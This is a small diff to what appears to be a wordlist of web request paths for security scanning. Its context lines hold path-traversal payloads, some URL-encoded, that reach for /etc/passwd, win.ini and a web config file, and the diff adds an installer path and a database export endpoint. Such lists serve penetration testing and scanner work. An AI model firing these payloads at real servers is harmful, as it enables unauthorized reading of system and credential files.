@@ -2487,3 +2487,5 @@
 /Electron/download/windows/..\..\..\Http\webroot\config.json
 /Electron/download/windows/\windows\win.ini
 /public/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e/etc/passwd
+/core/install.php
+/api/v1/database/export
